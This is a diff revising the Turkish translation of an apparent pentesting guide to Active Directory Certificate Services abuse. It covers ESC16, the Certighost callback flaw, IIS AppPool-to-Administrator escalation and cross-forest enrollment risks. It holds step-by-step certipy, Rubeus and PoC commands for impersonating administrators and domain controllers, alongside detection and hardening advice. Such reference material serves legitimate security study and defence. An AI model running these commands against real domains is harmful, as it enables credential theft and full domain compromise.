-Active Directory Certificate Services (AD CS) ortamının **ESC16**'ya karşı savunmasız olup olmadığını belirlemek için.
+Active Directory Certificate Services (AD CS) ortamının **ESC16** güvenlik açığına sahip olup olmadığını belirlemek için
 
 ```bash
 certipy find -u 'attacker@corp.local' -p '' -dc-ip 10.0.0.100 -stdout -vulnerable
 ```
 
-**Adım 1: Kurban hesabının başlangıç UPN değerini oku (İsteğe bağlı - geri yükleme için).**  
+**1. Adım: Kurban hesabının ilk UPN değerini okuyun (isteğe bağlı - geri yükleme için).**
 
 
 ```bash
@@ -987,7 +987,7 @@ certipy account \
     read
 ```
 
-**Adım 2: Kurban hesabının UPN'sini hedef yöneticinin `sAMAccountName` değeriyle güncelleyin.  **  
+**2. Adım: Kurban hesabının UPN değerini hedef yöneticinin `sAMAccountName` değerine güncelleyin.**
 
 ```bash
 certipy account \
@@ -996,7 +996,7 @@ certipy account \
     -user 'victim' update
 ```
 
-**Adım 3: ("Kurban" hesabının kimlik bilgilerini (gerekirse) elde edin (ör. Shadow Credentials aracılığıyla).**
+**3. Adım: (Gerekirse) "Kurban" hesabının kimlik bilgilerini edinin (ör. Shadow Credentials aracılığıyla).**
 
 ```shell
 certipy shadow \
@@ -1005,13 +1005,13 @@ certipy shadow \
     auto
 ```
 
-**Adım 4: ESC16 yapılandırılmış CA üzerinde, hesabın kayıt olabileceği bir client-authentication şablonundan (ör. "User") "victim" kullanıcı olarak sertifika isteyin.** CA, verilen sertifikadan SID security extension'ı çıkarır; ancak bu tek başına kullanılabilir bir kimlik doğrulama eşlemesi oluşturmaz. Kerberos credential cache ortam değişkenini ayarlayın (shell komutu):
+**4. Adım: ESC16 yapılandırılmış CA'de, hesabın kayıt olabildiği istemci kimlik doğrulama şablonundan (ör. "User") "kurban" kullanıcı olarak bir sertifika isteyin.** CA, düzenlenen sertifikadan SID güvenlik uzantısını çıkarır; ancak bu, tek başına kullanılabilir bir kimlik doğrulama eşlemesi sağlamaz. Kerberos kimlik bilgisi önbelleği ortam değişkenini ayarlayın (kabuk komutu):
 
 ```bash
 export KRB5CCNAME=victim.ccache
 ```
 
-Ardından sertifikayı talep edin:
+Ardından sertifikayı isteyin:
 
 ```bash
 certipy req \
@@ -1020,7 +1020,7 @@ certipy req \
     -template 'User'
 ```
 
-**Adım 5: "victim" hesabının UPN'sini eski haline döndürün.**
+**Adım 5: "Kurban" hesabının UPN'sini geri alın.**
 
 ```bash
 certipy account \
@@ -1029,7 +1029,7 @@ certipy account \
     -user 'victim' update
 ```
 
-**6. Adım: Bu zayıf eşlemeyi kabul eden eski veya uyumluluk modundaki bir KDC'de hedef yönetici olarak kimlik doğrulayın.**
+**Bu zayıf eşlemeyi kabul eden eski veya uyumluluk modundaki bir KDC'de hedef yönetici olarak kimlik doğrulaması yapın.**
 
 ```bash
 certipy auth \
@@ -1037,84 +1037,84 @@ certipy auth \
     -username 'administrator' -domain 'corp.local'
 ```
 
-## Rogue LDAP/LSA chase callback identity substitution (Certighost / CVE-2026-54121)
+## <span class="translation-source-anchor" id="rogue-ldaplsa-chase-callback-identity-substitution-certighost--cve-2026-54121"></span>Sahte LDAP/LSA takip geri çağrısı kimlik ikamesi (Certighost / CVE-2026-54121)
 
-### Açıklama
+### <span class="translation-source-anchor" id="explanation-18"></span>Açıklama
 
-**Certighost**, CA'nın verilen sertifikaya yerleştirilecek kimliği belirlemek için isteği gönderen tarafından sağlanan istek özniteliklerine güvendiği bir **AD CS enrollment chase / callback path**'ini kötüye kullanır. Herkese açık PoC'de hazırlanan istek şunları içerir:<sup>[[1]](#references)[[2]](#references)</sup>
+**Certighost** , CA'nın verilen sertifikaya yerleştirilmesi gereken kimliği belirlemek için istekte bulunanın sağladığı istek özniteliklerine güvendiği bir **AD CS kayıt takip / geri çağrı yolunu** kötüye kullanır. Herkese açık PoC'de oluşturulan istek şunları içerir:<sup>[[1]](#references)[[2]](#references)</sup>
 
-- **`cdc`**: CA'nın bağlantı kuracağı, saldırganın kontrolündeki ana bilgisayar/IP
-- **`rmd`**: kimliğine bürünülecek **hedef Domain Controller DNS adı**
+- **`cdc`**: CA'nın bağlanacağı, saldırganın kontrolündeki ana bilgisayar/IP
+- **`rmd`**: taklit edilecek **hedef Etki Alanı Denetleyicisinin DNS adı**
 
-CA bu chase'i izlerse, **SMB/LSA (`445`)** ve **LDAP (`389`)** üzerinden saldırgana bağlanır. Saldırgan, callback oturumunun geçerli bir domain principal olarak kimlik doğrulaması yapması için **gerçek bir makine hesabı** (genellikle varsayılan **`ms-DS-MachineAccountQuota`** kullanılarak oluşturulur) kullanır; ancak sahte servisler bunun yerine **hedef DC'nin** kimlik özniteliklerini döndürür:
+CA bu takibi gerçekleştirirse saldırgana **SMB/LSA (`445`)** ve **LDAP (`389`)** üzerinden bağlanır. Saldırgan, geri çağrı oturumunun geçerli bir etki alanı sorumlusu olarak kimlik doğrulaması yapması için **gerçek bir makine hesabı** kullanır (genellikle varsayılan **`ms-DS-MachineAccountQuota`** aracılığıyla oluşturulur); ancak sahte hizmetler bunun yerine **hedef DC'nin** kimlik özniteliklerini döndürür:
 
 - `sAMAccountName`
 - `objectSid` / SID
 - `dNSHostName`
 
-CA, **döndürülen kimliği kimliği doğrulanmış callback principal'a kriptografik olarak bağlamazsa**, oturum saldırganın kontrolündeki makine hesabı olarak kimlik doğrulaması yapmış olsa bile **Domain Controller** için sertifika verebilir. Bu hata kavramsal olarak **Certifried**'den farklıdır: saldırgan, `dNSHostName` gibi AD özniteliklerini yeniden yazmak yerine **CA callback çözümlemesi sırasında kimlik verilerini değiştirir**.<sup>[[2]](#references)</sup>
+CA, döndürülen kimliği kimliği doğrulanmış geri çağrı sorumlusuna **şifreleme yoluyla bağlamazsa**, oturum saldırganın kontrolündeki makine hesabıyla kimlik doğrulaması yapmış olsa bile **Etki Alanı Denetleyicisi** için sertifika verebilir. Bu hata, kavramsal olarak **Certifried**'den farklıdır: saldırgan, `dNSHostName` gibi AD özniteliklerini yeniden yazmak yerine **CA geri çağrı çözümlemesi sırasında kimlik verilerini ikame eder**.<sup>[[2]](#references)</sup>
 
-**Gerekli koşullar:**
+**Gerekli ön koşullar:**
 
-- Düşük ayrıcalıklı **domain kimlik bilgileri**
-- Bir bilgisayar hesabı **oluşturma veya yeniden kullanma** olanağı
-- **CA** ile saldırganın kontrolündeki `389` ve `445` numaralı **portlar** arasında ağ erişimi
-- Savunmasız / yamalanmamış CA istek yolu (**14 Temmuz 2026** tarihli Microsoft güncellemesi, **`cdc` için DC doğrulaması** ve **çözümlenen SID karşılaştırması** ekledi)
+- Düşük ayrıcalıklı **etki alanı kimlik bilgileri**
+- Bir **bilgisayar hesabı oluşturabilme veya mevcut bir hesabı yeniden kullanabilme**
+- **CA'dan** saldırganın kontrolündeki **`389` ve `445` numaralı bağlantı noktalarına** ağ erişimi
+- Güvenlik açığı bulunan / yamalanmamış CA istek yolu (**14 Temmuz 2026** tarihli Microsoft güncellemesi, **`cdc` için DC doğrulaması** ve **çözümlenen SID karşılaştırması** ekledi)
 
-Elde edilen **`.pfx`**, ardından **PKINIT** için kullanılabilir; bu işlem bir **`.ccache`** ve yayımlanmış PoC akışında **hedef DC'nin NT hash'ini** üretir. Bu hash normalde **domain'in tamamen ele geçirilmesi** için yeterlidir.
+Ortaya çıkan **`.pfx`** daha sonra **PKINIT** için kullanılabilir; böylece bir **`.ccache`** ve yayımlanan PoC akışında **hedef DC'nin NT karması** elde edilir. Bu, normalde **etki alanının tamamen ele geçirilmesi** için yeterlidir.
 
-### Kötüye kullanım
+### <span class="translation-source-anchor" id="abuse-9"></span>Kötüye Kullanım
 
-Herkese açık PoC tüm zinciri otomatikleştirir:<sup>[[1]](#references)</sup>
+Herkese açık PoC, tüm zinciri otomatikleştirir:<sup>[[1]](#references)</sup>
 
-1. Saldırganın kontrolündeki bir **makine hesabı** oluşturun veya yeniden kullanın.
-2. `389` ve `445` portlarında **sahte LDAP ve SMB/LSA listener'ları** başlatın.
+1. Saldırganın kontrolündeki bir **makine hesabı** oluşturun veya mevcut bir hesabı yeniden kullanın.
+2. `389` ve `445` numaralı bağlantı noktalarında **sahte LDAP ve SMB/LSA dinleyicilerini** başlatın.
 3. Saldırganın kontrolündeki **`cdc`** ve hedef **`rmd`** özniteliklerini içeren bir sertifika isteği gönderin.
-4. CA'nın, kontrol edilen makine hesabı olarak sahte listener'larda kimlik doğrulaması yapmasını sağlayın; kimlik sorgularını ise **hedef DC'nin** öznitelikleriyle yanıtlayın.
-5. CA tarafından imzalanmış bir **DC sertifikası** alın ve bunu **PKINIT** için kullanın.
+4. CA'nın denetlediğiniz makine hesabı olarak sahte dinleyicilere kimlik doğrulaması yapmasını sağlayın; kimlik sorgularını yanıtlarken **hedef DC** özniteliklerini kullanın.
+5. CA tarafından imzalanmış bir **DC sertifikası** alın ve ardından bunu **PKINIT** için kullanın.
 
 ```bash
 sudo python3 certighost.py -d playground.local -u lowpriv -p 'Password1234' --dc-ip 192.168.1.10
 ```
 
-PoC için kullanışlı çalışma zamanı bayrakları:
+PoC'deki kullanışlı çalışma zamanı bayrakları:
 
-- `--listener <ip>`: `cdc` içinde duyurulan callback IP'sini açıkça seçer
-- `--computer-name <NAME$>`: yeni bir tane oluşturmak yerine mevcut bir makine hesabını yeniden kullanır
+- `--listener <ip>`: `cdc` içinde duyurulan geri çağrı IP'sini açıkça seçer
+- `--computer-name <NAME$>`: yeni bir hesap oluşturmak yerine mevcut bir makine hesabını yeniden kullanır
 
 **Operasyonel notlar:**
 
-- PoC, **ayrıcalıklı** `389` ve `445` portlarına bağlandığı için **root** gerektirir.
-- Başarılı exploitation, yerel olarak bir **DC `.pfx`** ve bir **Kerberos `.ccache`** dosyası yazar.
-- Sertifika bir **Domain Controller hesabına** eşleştiğinden, sonraki işlemler arasında **sertifika tabanlı Kerberos auth**, **DCSync** ve kurtarılan **makine NT hash'inin** yeniden kullanılması yer alabilir.<sup>[[2]](#references)</sup>
+- PoC, **ayrıcalıklı bağlantı noktalarına** (`389` ve `445`) bağlandığı için **root** gerektirir.
+- Başarılı istismar, yerel olarak bir **DC `.pfx`** ve bir **Kerberos `.ccache`** dosyası yazar.
+- Sertifika bir **Etki Alanı Denetleyicisi hesabıyla** eşleştiğinden sonraki işlemler arasında **sertifika tabanlı Kerberos kimlik doğrulaması**, **DCSync** ve kurtarılan **makine NT karmasının** yeniden kullanılması bulunabilir.<sup>[[2]](#references)</sup>
 
-## IIS AppPool makine kaydıyla aynı host'ta Administrator olma
+## <span class="translation-source-anchor" id="iis-apppool-machine-enrollment-to-same-host-administrator"></span>IIS AppPool makine kaydının aynı ana makinedeki Administrator hesabına yükseltilmesi
 
-`ApplicationPoolIdentity` olarak çalışan bir IIS pool, ağ kaynaklarına giden erişimde host'un **computer account** hesabını kullanır. Bu nedenle `IIS AppPool\<POOL>` olarak code execution, yerel token'da düşük ayrıcalıklı kalırken CA'nın `HOST$` olarak doğruladığı bir AD CS isteği gönderebilir; bu, token impersonation veya Potato tarzı yerel privilege escalation değil, giden kimlik geçişidir.<sup>[[19]](#references)[[20]](#references)</sup>
+`ApplicationPoolIdentity` olarak çalışan bir IIS havuzu, ağ kaynaklarına giden bağlantılarda ana makinesinin **bilgisayar hesabını** kullanır. Bu nedenle, `IIS AppPool\<POOL>` olarak kod yürütme yerel belirteçte düşük ayrıcalıklı kalırken CA'nın istekte kimlik doğrulamasını `HOST$` olarak yaptığı bir AD CS isteği gönderebilir; bu, belirteç taklidi değil, dışarı giden bir kimlik geçişidir, Potato tarzı yerel ayrıcalık yükseltmesi de değildir.<sup>[[19]](#references)[[20]](#references)</sup>
 
-Bu zincir; domain'e katılmış bir IIS host, RPC üzerinden erişilebilen bir Enterprise CA, bilgisayarın enrollment hakkına sahip olduğu yayımlanmış bir makine kimlik doğrulama şablonu, PKINIT desteği ve KDC/SMB erişilebilirliği gerektirir. Özel bir pool identity, giden principal'ı değiştirdiğinden `HOST$` olduğunu varsaymadan önce pool'un gerçekten `ApplicationPoolIdentity` kullandığını doğrulayın.<sup>[[19]](#references)[[20]](#references)</sup>
+Bu zincir; etki alanına katılmış bir IIS ana makinesi, RPC üzerinden erişilebilen bir Enterprise CA, bilgisayarın kayıt yetkisine sahip olduğu yayımlanmış bir makine kimlik doğrulama şablonu, PKINIT desteği ve KDC/SMB erişilebilirliği gerektirir. Özel bir havuz kimliği dış giden sorumluyu değiştirir; bu nedenle `ApplicationPoolIdentity` kullandığını doğrulamadan `HOST$` olduğunu varsaymayın.<sup>[[19]](#references)[[20]](#references)</sup>
 
-### Saldırganın kontrolündeki anahtarla kayıt
+### <span class="translation-source-anchor" id="attacker-controlled-key-enrollment"></span>Saldırganın kontrolündeki anahtarla kayıt
 
-Anahtar çiftini ve CSR'ı IIS sunucusunun dışında oluşturun ve private key'i saklayın. Ele geçirilmiş worker'dan **yalnızca CSR'ı** gönderin. [Certi-Bhai ASPX PoC](https://github.com/incredibleindishell/Certi-Bhai/blob/main/IIS_Privilege_escalation/cert.aspx), `CertificateAuthority.Request` örneğini oluşturur, `CertificateTemplate:Machine` ayarını yapar, `ICertRequest::Submit` çağrısını yapar ve verilen sertifikayı döndürür. CA yapılandırma dizesi olarak `CAHOST\CA-NAME` kullanın; standart bir `Machine` şablonu subject'i AD'den oluşturduğundan, isteği gönderenin sağladığı subject/SAN verileri gerekmez.<sup>[[18]](#references)[[19]](#references)[[21]](#references)</sup>
+Anahtar çiftini ve CSR'yi IIS sunucusunun dışında oluşturun ve özel anahtarı saklayın. Ele geçirilmiş worker'dan **yalnızca CSR'yi** gönderin. [Certi-Bhai ASPX PoC](https://github.com/incredibleindishell/Certi-Bhai/blob/main/IIS_Privilege_escalation/cert.aspx), `CertificateAuthority.Request` örneğini oluşturur, `CertificateTemplate:Machine` değerini ayarlar, `ICertRequest::Submit` çağrısını yapar ve verilen sertifikayı döndürür. CA yapılandırma dizesi olarak `CAHOST\CA-NAME` kullanın; normal bir `Machine` şablonu konu adını AD'den oluşturur, dolayısıyla istekte bulunanın sağladığı konu/SAN verileri gerekmez.<sup>[[18]](#references)[[19]](#references)[[21]](#references)</sup>
 
-Döndürülen sertifikayı **eşleşen ve saklanan anahtarla** birleştirin. `certutil -MergePFX machine_cert.cer machine_cert.pfx` komutu yalnızca Windows sertifikayı erişilebilir bir private key ile zaten ilişkilendirebiliyorsa çalışır; ayrı PEM dosyaları için PKCS#12'yi açıkça oluşturun:<sup>[[19]](#references)[[23]](#references)</sup>
+Döndürülen sertifikayı **eşleşen ve saklanan anahtarla** birleştirin. `certutil -MergePFX machine_cert.cer machine_cert.pfx` yalnızca Windows sertifikayı erişilebilir bir özel anahtarla zaten ilişkilendirebiliyorsa çalışır; ayrı PEM dosyaları için PKCS#12'yi açıkça oluşturun:<sup>[[19]](#references)[[23]](#references)</sup>
 
 ```bash
 openssl pkcs12 -export -in machine_cert.cer -inkey machine_cert.key \
   -out machine_cert.pfx -name 'HOST$'
 ```
 
-PFX'i PKINIT için kullanın ve döndürülen computer TGT'yi hemen enjekte etmek yerine base64 olarak saklayın:<sup>[[5]](#references)[[19]](#references)</sup>
+PKINIT için PFX'yi kullanın ve döndürülen bilgisayar TGT'sini hemen içeri aktarmak yerine base64 olarak saklayın:<sup>[[5]](#references)[[19]](#references)</sup>
 
 ```powershell
 Rubeus.exe asktgt /user:HOST$ /domain:DOMAIN /certificate:machine_cert.pfx `
   /password:PFX_PASSWORD /nowrap
 ```
 
-### S4U2Self artı aynı ana makinede hizmet ikamesi
+### <span class="translation-source-anchor" id="s4u2self-plus-same-host-service-substitution"></span>S4U2Self ve aynı ana makinedeki hizmetin ikamesi
 
-S4U2Self, bir hizmetin başka bir kullanıcının yetkilendirme verilerini içeren, **kendisine** yönelik bir ticket almasını sağlar. Bilgisayar TGT’siyle Rubeus, ayrıcalıklı bir kullanıcı için bu ticket’ı isteyebilir, döndürülen KRB-CRED içindeki hizmet adını CIFS olarak değiştirebilir ve ticket’ı enjekte edebilir. Bu, yerel “delegate to thyself” primitive’idir: S4U2Proxy veya bir `msDS-AllowedToDelegateTo` girdisi gerektirmez.<sup>[[5]](#references)[[17]](#references)[[22]](#references)</sup>
+S4U2Self, bir hizmetin başka bir kullanıcının yetkilendirme verilerini içeren **kendisine yönelik** bir bilet almasını sağlar. Bilgisayar TGT'siyle Rubeus, ayrıcalıklı bir kullanıcı için bu bileti isteyebilir, döndürülen KRB-CRED içindeki hizmet adını CIFS olarak değiştirebilir ve bileti enjekte edebilir. Bu, yerel “kendine devret” ilkelidir: S4U2Proxy veya `msDS-AllowedToDelegateTo` girdisi gerektirmez.<sup>[[5]](#references)[[17]](#references)[[22]](#references)</sup>
 
 ```powershell
 Rubeus.exe s4u /self /impersonateuser:Administrator `
@@ -1124,56 +1124,56 @@ klist
 dir \\HOST.DOMAIN\C$
 ```
 
-Değiştirilmiş ticket yalnızca **aynı bilgisayar hesabına/anahtarına** ait servisler tarafından kullanılabilir (burada, `HOST` üzerindeki CIFS). Bu, diğer domain makinelerinde kullanılabilen yeniden kullanılabilir bir Administrator ticket değildir. Ayrıca gösterilen sonuç, Administrator olarak ayrıcalıklı SMB/dosya sistemi erişimidir; yerel bir `NT AUTHORITY\SYSTEM` süreci elde etmek için ayrıca uzaktan çalıştırma adımı gerekir.<sup>[[5]](#references)[[17]](#references)[[19]](#references)</sup>
+Değiştirilen bilet yalnızca **aynı bilgisayar hesabındaki/anahtarındaki** hizmetler tarafından kullanılabilir (burada, `HOST` üzerindeki CIFS). Diğer etki alanı bilgisayarlarında kullanılabilecek yeniden kullanılabilir bir Administrator bileti değildir. Ayrıca, gösterilen sonuç Administrator olarak ayrıcalıklı SMB/dosya sistemi erişimidir; yerel bir `NT AUTHORITY\SYSTEM` işlemi elde etmek için yine de ayrı bir uzaktan yürütme adımı gerekir.<sup>[[5]](#references)[[17]](#references)[[19]](#references)</sup>
 
-### Tespit ve sağlamlaştırma
+### <span class="translation-source-anchor" id="detection-and-hardening"></span>Tespit ve güçlendirme
 
-- CA üzerinde, IIS sunucu hesaplarının beklenmedik `Machine` template istekleri için Certification Services **4886** (istek alındı) ve **4887** (verildi) olaylarını ilişkilendirin.<sup>[[19]](#references)[[24]](#references)</sup>
-- DC’lerde, sertifika ön kimlik doğrulaması kullanıldığında **4768** olayı sertifika alanlarını içerir; web sunucusu hesapları için olağandışı PKINIT TGT isteklerine yönelik uyarılar oluşturun. Ardından ayrıcalıklı bir taklit edilen kimliği ve aynı host’u içeren **4769** isteklerini inceleyin. Rubeus `/altservice` KRB-CRED servis adını istemci tarafında yeniden yazdığı için, DC tarafındaki 4769 servis adının `cifs` olmasını şart koşmayın.<sup>[[5]](#references)[[25]](#references)[[26]](#references)</sup>
-- `w3wp.exe` işleminin CA RPC uç noktalarına erişmesini, beklenmedik ASPX dosyalarının oluşturulmasını, Kerberos kimlik doğrulamalı yönetim paylaşımlarına erişimi ve sır dökme etkinliklerini araştırın. Mümkün olduğunda uygulama katmanının CA RPC/KDC/SMB erişimini kısıtlayın ve operasyonel olarak gerekli olmayan bilgisayar kayıt izinlerini veya makine kimlik doğrulama template’lerini kaldırın.<sup>[[19]](#references)</sup>
+- CA'de, Certification Services olaylarından **4886** (istek alındı) ve **4887** (verildi) kayıtlarını ilişkilendirerek IIS sunucusu hesaplarının beklenmedik `Machine` şablonu isteklerini tespit edin.<sup>[[19]](#references)[[24]](#references)</sup>
+- DC'lerde, sertifika ön kimlik doğrulaması kullanıldığında **4768** olayı sertifika alanlarını içerir; web sunucusu hesapları için olağandışı PKINIT TGT isteklerine karşı uyarı oluşturun. Ardından, ayrıcalıklı kimliğe bürünülmüş bir kimliği ve aynı ana bilgisayarı içeren **4769** isteklerini inceleyin. Rubeus `/altservice`, KRB-CRED hizmet adını istemci tarafında değiştirdiğinden, DC tarafındaki 4769 hizmet adının `cifs` olmasını şart koşmayın.<sup>[[5]](#references)[[25]](#references)[[26]](#references)</sup>
+- `w3wp.exe`'nin CA RPC uç noktalarına erişmesini, beklenmedik ASPX dosyalarının oluşturulmasını, Kerberos kimlik doğrulamasıyla yönetim paylaşımlarına erişilmesini ve sırları dökme etkinliklerini araştırın. Mümkün olduğunda uygulama katmanının CA RPC/KDC/SMB erişimini kısıtlayın ve operasyonel açıdan gerekli olmayan bilgisayar kayıt haklarını veya makine kimlik doğrulama şablonlarını kaldırın.<sup>[[19]](#references)</sup>
 
-## Pasif Çatıyla Açıklanan Sertifikalar Kullanılarak Forest’ların Ele Geçirilmesi
+## <span class="translation-source-anchor" id="compromising-forests-with-certificates-explained-in-passive-voice"></span>Sertifikalarla Ormanların Ele Geçirilmesi Edilgen Çatıda Açıklandı
 
-### Ele Geçirilmiş CA’lar Tarafından Forest Trust’larının Kırılması
+### <span class="translation-source-anchor" id="breaking-of-forest-trusts-by-compromised-cas"></span>Ele Geçirilmiş CA'lerle Orman Güven İlişkilerinin Kırılması
 
-**Forest’lar arası kayıt** yapılandırması nispeten kolay hâle getirilmiştir. Kaynak forest’taki **root CA sertifikası**, yöneticiler tarafından **hesap forest’larına yayımlanır** ve kaynak forest’taki **enterprise CA** sertifikaları, her hesap forest’ındaki **`NTAuthCertificates` ve AIA kapsayıcılarına eklenir**. Açıklamak gerekirse, bu düzenleme, kaynak forest’taki **CA’ya PKI’sini yönettiği diğer tüm forest’lar üzerinde tam kontrol sağlar**. Bu CA’nın **saldırganlar tarafından ele geçirilmesi durumunda**, hem kaynak hem de hesap forest’larındaki tüm kullanıcılar için sertifikalar **saldırganlar tarafından taklit edilebilir** ve böylece forest’ın güvenlik sınırı aşılabilir.<sup>[[6]](#references)</sup>
+**Ormanlar arası kayıt** yapılandırması nispeten kolay hale getirilmiştir. Kaynak ormanın **kök CA sertifikası** , yöneticiler tarafından **hesap ormanlarında yayımlanır** ve kaynak ormandaki **kurumsal CA** sertifikaları, her hesap ormanındaki **`NTAuthCertificates` ve AIA kapsayıcılarına eklenir**. Açıklığa kavuşturmak gerekirse, bu düzenleme **kaynak ormandaki CA'ye, PKI'yi yönettiği diğer tüm ormanlar üzerinde tam denetim** verir. Bu CA'nin **saldırganlar tarafından ele geçirilmesi** durumunda, hem kaynak hem de hesap ormanlarındaki tüm kullanıcılar için sertifikalar **onlar tarafından sahte olarak oluşturulabilir** ve böylece ormanın güvenlik sınırı aşılmış olur.<sup>[[6]](#references)</sup>
 
-### Yabancı Principal’lara Verilen Kayıt Ayrıcalıkları
+### <span class="translation-source-anchor" id="enrollment-privileges-granted-to-foreign-principals"></span>Yabancı Asillere Verilen Kayıt Ayrıcalıkları
 
-Çoklu forest ortamlarında, **Authenticated Users veya yabancı principal’lara** (Enterprise CA’nın bulunduğu forest dışındaki kullanıcılar/gruplar) **kayıt ve düzenleme hakları** tanıyan sertifika template’leri **yayımlayan** Enterprise CA’lara karşı dikkatli olunmalıdır.\
-Bir trust üzerinden kimlik doğrulaması yapıldığında, AD kullanıcının token’ına **Authenticated Users SID’sini** ekler. Dolayısıyla, bir domain’de **Authenticated Users’a kayıt hakları tanıyan** bir template’e sahip Enterprise CA varsa, farklı bir forest’tan bir kullanıcı bu template’e **kayıt yaptırabilir**. Benzer şekilde, bir template aracılığıyla **yabancı bir principal’a açıkça kayıt hakları verilirse**, böylece **forest’lar arasında bir erişim kontrolü ilişkisi oluşturulur** ve bir forest’taki principal’ın başka bir forest’taki template’e **kayıt yaptırması** mümkün olur.
+Çok ormanlı ortamlarda, **sertifika şablonları yayımlayan** ve **Kimliği Doğrulanmış Kullanıcılara veya yabancı asillere** (kurumsal CA'nin ait olduğu ormanın dışındaki kullanıcılar/gruplar) **kayıt ve düzenleme hakları** tanıyan Kurumsal CA'lerle ilgili dikkatli olunmalıdır.\
+Bir güven ilişkisi üzerinden kimlik doğrulaması yapıldığında, AD kullanıcının belirtecine **Kimliği Doğrulanmış Kullanıcılar SID'sini** ekler. Dolayısıyla, bir etki alanında **Kimliği Doğrulanmış Kullanıcılara kayıt hakkı tanıyan** bir şablona sahip Kurumsal CA varsa, başka bir ormandaki bir kullanıcı potansiyel olarak bu şablona **kayıt olabilir**. Benzer şekilde, bir şablon tarafından **yabancı bir asile açıkça kayıt hakları veriliyorsa**, bu durum **ormanlar arası bir erişim denetimi ilişkisi** oluşturur ve bir ormandaki bir asilin başka bir ormandaki şablona **kaydolmasını** sağlar.
 
-Her iki senaryo da forest’lar arasındaki **saldırı yüzeyini genişletir**. Bir saldırgan, yabancı bir domain’de ek ayrıcalıklar elde etmek için sertifika template’inin ayarlarından yararlanabilir.<sup>[[6]](#references)</sup>
+Her iki senaryo da bir ormandan diğerine **saldırı yüzeyinin genişlemesine** yol açar. Sertifika şablonunun ayarları, saldırganın yabancı bir etki alanında ek ayrıcalıklar elde etmesi için istismar edilebilir.<sup>[[6]](#references)</sup>
 
 
 ## <span class="translation-source-anchor" id="references"></span>Kaynaklar
 
 - [1] [aniqfakhrul/CVE-2026-54121 PoC deposu](https://github.com/aniqfakhrul/CVE-2026-54121)
 - [2] [H0j3n - Certighost teknik analizi](https://gist.github.com/H0j3n/a5ef2609b5f2944ac2390a191a534c26)
-- [3] [Certify 2.0 – SpecterOps Blog](https://specterops.io/blog/2025/08/11/certify-2-0/)
+- [3] [Certify 2.0 – SpecterOps Blogu](https://specterops.io/blog/2025/08/11/certify-2-0/)
 - [4] [GhostPack/Certify](https://github.com/GhostPack/Certify)
 - [5] [GhostPack/Rubeus](https://github.com/GhostPack/Rubeus)
-- [6] [SpecterOps – Certified Pre-Owned: Active Directory Certificate Services’in Kötüye Kullanılması](https://specterops.io/wp-content/uploads/sites/3/2022/06/Certified_Pre-Owned.pdf)
+- [6] [SpecterOps – Sertifikalı ve Sahibi Belirli: Active Directory Sertifika Hizmetlerinin Kötüye Kullanılması](https://specterops.io/wp-content/uploads/sites/3/2022/06/Certified_Pre-Owned.pdf)
 - [7] [Oliver Lyak – Certipy 4.0: ESC9, ESC10, BloodHound GUI, Yeni Kimlik Doğrulama ve İstek Yöntemleri ve Daha Fazlası](https://research.ifcr.dk/certipy-4-0-esc9-esc10-bloodhound-gui-new-authentication-and-request-methods-and-more-7237d88061f7)
-- [8] [SpecterOps – Shadow Credentials: Hesap Ele Geçirme için Key Trust Hesap Eşlemesinin Kötüye Kullanılması](https://specterops.io/blog/2021/06/17/shadow-credentials-abusing-key-trust-account-mapping-for-account-takeover/)
-- [9] [CQure Academy – Gelişmiş Anahtarın (Yanlış) Kullanımı Öyküsü](https://cqureacademy.com/blog/enhanced-key-usage)
-- [10] [Compass Security – RPC Üzerinden AD Certificate Services’e Relay](https://blog.compass-security.com/2022/11/relaying-to-ad-certificate-services-over-rpc/)
-- [11] [hajo – ESC12: YubiHSM ile ADCS CA’ya Shell Erişimi](https://pkiblog.knobloch.info/esc12-shell-access-to-adcs-ca-with-yubihsm)
+- [8] [SpecterOps – Gölge Kimlik Bilgileri: Hesap Ele Geçirmek için Anahtar Güveni Hesap Eşlemesinin Kötüye Kullanılması](https://specterops.io/blog/2021/06/17/shadow-credentials-abusing-key-trust-account-mapping-for-account-takeover/)
+- [9] [CQure Academy – Gelişmiş Anahtarın (Yanlış) Kullanımının Öyküsü](https://cqureacademy.com/blog/enhanced-key-usage)
+- [10] [Compass Security – RPC üzerinden AD Sertifika Hizmetlerine Aktarma](https://blog.compass-security.com/2022/11/relaying-to-ad-certificate-services-over-rpc/)
+- [11] [hajo – ESC12: YubiHSM ile ADCS CA'ya kabuk erişimi](https://pkiblog.knobloch.info/esc12-shell-access-to-adcs-ca-with-yubihsm)
 - [12] [SpecterOps – ADCS ESC13 Kötüye Kullanım Tekniği](https://specterops.io/blog/2024/02/14/adcs-esc13-abuse-technique/)
 - [13] [SpecterOps – ADCS ESC14 Kötüye Kullanım Tekniği](https://specterops.io/blog/2024/02/28/adcs-esc14-abuse-technique/)
 - [14] [Certipy Wiki – Ayrıcalık Yükseltme (ESC1-ESC17)](https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation)
-- [15] [TrustedSec – EKUwu: Sıradan Bir Başka AD CS ESC Değil](https://trustedsec.com/blog/ekuwu-not-just-another-ad-cs-esc)
-- [16] [Furious5 – AD CS ESC16: Yanlış Yapılandırma ve İstismar](https://medium.com/@muneebnawaz3849/ad-cs-esc16-misconfiguration-and-exploitation-9264e022a8c6)
-- [17] [Charlie Clark – “Delegate 2 Thyself” Konusunu Yeniden Ele Almak](https://exploit.ph/revisiting-delegate-2-thyself.html)
-- [18] [incredibleindishell/Certi-Bhai – IIS AD CS kayıt PoC’si](https://github.com/incredibleindishell/Certi-Bhai/blob/main/IIS_Privilege_escalation/cert.aspx)
-- [19] [Mannu Linux – AD CS RPC Uç Noktası Üzerinden IIS AppPool’dan Ayrıcalık Yükseltme](https://mannulinux.org/2026/08/Privilege-escalation-from-IIS-AppPool-to-NT-AuthoritySYSTEM-via-AD-CS-RPC-endpoint.html)
+- [15] [TrustedSec – EKUwu: Sıradan Bir AD CS ESC'sinden Daha Fazlası](https://trustedsec.com/blog/ekuwu-not-just-another-ad-cs-esc)
+- [16] [Furious5 – AD CS ESC16: Hatalı Yapılandırma ve İstismar](https://medium.com/@muneebnawaz3849/ad-cs-esc16-misconfiguration-and-exploitation-9264e022a8c6)
+- [17] [Charlie Clark – “Kendine Yetki Devret” Konusunu Yeniden Ele Almak](https://exploit.ph/revisiting-delegate-2-thyself.html)
+- [18] [incredibleindishell/Certi-Bhai – IIS AD CS kayıt PoC'si](https://github.com/incredibleindishell/Certi-Bhai/blob/main/IIS_Privilege_escalation/cert.aspx)
